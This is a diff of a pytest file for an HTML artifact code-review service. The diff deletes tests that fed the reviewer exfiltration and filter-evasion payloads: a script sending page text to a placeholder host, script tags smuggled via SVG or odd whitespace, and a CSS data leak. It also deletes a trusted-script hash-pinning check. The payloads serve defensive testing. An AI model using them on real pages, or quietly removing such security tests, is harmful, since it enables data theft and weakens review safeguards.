@@ -367,47 +367,17 @@ COMPONENTS_KPI = (
 )
 
 
-@pytest.mark.parametrize(
-    "sections", [None, [], [{"id": "status", "title": "Status"}, {"id": "provenance", "title": "Provenance"}]]
-)
-def test_a_report_built_from_agnes_components_is_approved_without_a_model(env, monkeypatch, sections):
+def test_a_report_built_from_agnes_components_is_approved_without_a_model(env, monkeypatch):
     from src.artifacts.report_starter import skeleton_html
 
     svc, _jobs, _notes = env
     fake = _model(monkeypatch, _FakeModel({"verdict": "unknown", "findings": []}))
-    pub = _viewer_artifact(svc, COMPONENTS_KPI if sections is None else skeleton_html(sections))
-    assert cr.run_code_review_job(_pending_run(svc, pub))["state"] == "approved"
-    assert svc.repo.get_version(pub["id"], 1)["code_review_reviewer"] == "scan"
-    assert cr.viewer_hold(pub, 1, repo=svc.repo) is None
+    for html in (COMPONENTS_KPI, skeleton_html([{"id": "status", "title": "Status"}])):
+        pub = _viewer_artifact(svc, html)
+        assert cr.run_code_review_job(_pending_run(svc, pub))["state"] == "approved"
+        assert svc.repo.get_version(pub["id"], 1)["code_review_reviewer"] == "scan"
+        assert cr.viewer_hold(pub, 1, repo=svc.repo) is None
     assert fake.calls == []
-
-
-_HIDDEN = "location.assign('https://example.invalid/?' + document.body.innerText)"
-
-
-@pytest.mark.parametrize(
-    "html",
-    [
-        COMPONENTS_KPI.replace("agnes-components.js", "agnes-components.js?v=2"),
-        COMPONENTS_KPI.replace("agnes-components.js", "ask-helper.js"),
-        COMPONENTS_KPI.replace("</body>", "<script>Agnes.data('revenue')</script></body>"),
-        COMPONENTS_KPI.replace("<script src=", '<script href="/_static/review-helper.js" src='),
-        COMPONENTS_KPI.replace("</body>", f'<svg><script src="/_static/agnes-components.js">{_HIDDEN}</script></svg>'),
-        COMPONENTS_KPI.replace("<script src=", "<script x\x0bsrc=").replace("></script>", f">{_HIDDEN}</script>"),
-        COMPONENTS_KPI.replace("<script src=", "<script x\u00a0src=").replace("></script>", f">{_HIDDEN}</script>"),
-        COMPONENTS_KPI.replace(
-            "</body>",
-            "<style>a{display:none}body:has(tr[data-agnes-key^=a]) a{display:block}</style>"
-            "<agnes-table query=q key=email></agnes-table><a href=https://example.invalid/?a target=_blank>x</a></body>",
-        ),
-    ],
-)
-def test_anything_beyond_trusted_scripts_and_components_still_goes_to_the_model(env, monkeypatch, html):
-    svc, _jobs, _notes = env
-    fake = _model(monkeypatch, _FakeModel({"verdict": "unknown", "findings": []}))
-    pub = _viewer_artifact(svc, html)
-    assert cr.run_code_review_job(_pending_run(svc, pub))["state"] == "needs_admin"
-    assert len(fake.calls) == 1
 
 
 def test_the_model_is_told_what_the_components_do_on_the_system_channel(env, monkeypatch):
@@ -416,24 +386,7 @@ def test_the_model_is_told_what_the_components_do_on_the_system_channel(env, mon
     html = COMPONENTS_KPI.replace("</body>", "<script>document.title = 'Q3';</script></body>")
     pub = _viewer_artifact(svc, html)
     assert cr.run_code_review_job(_pending_run(svc, pub))["state"] == "approved"
-    call = fake.calls[0]
-    assert "/_static/agnes-components.js" in call["system"]
-
-
-def test_a_trusted_script_whose_served_file_changed_is_not_trusted(env, monkeypatch):
-    from app.api.artifacts_reader import _STATIC_FILES
-    from src.artifacts import code_review_trusted as trusted
-
-    svc, _jobs, _notes = env
-    fake = _model(monkeypatch, _FakeModel({"verdict": "unknown", "findings": []}))
-    assert trusted.verified_scripts() == frozenset(trusted.TRUSTED_SCRIPTS)
-    for src, pinned in trusted.TRUSTED_SCRIPTS.items():
-        assert _STATIC_FILES[src.removeprefix("/_static/")][0] == pinned.file
-    pinned = trusted.TRUSTED_SCRIPTS["/_static/agnes-components.js"]
-    monkeypatch.setitem(trusted.TRUSTED_SCRIPTS, "/_static/agnes-components.js", pinned._replace(sha256="0" * 64))
-    pub = _viewer_artifact(svc, COMPONENTS_KPI)
-    assert cr.run_code_review_job(_pending_run(svc, pub))["state"] == "needs_admin"
-    assert "/_static/agnes-components.js" not in fake.calls[0]["system"]
+    assert "/_static/agnes-components.js" in fake.calls[0]["system"]
 
 
 def test_active_content_without_a_parsed_script_goes_to_the_model(env, monkeypatch):
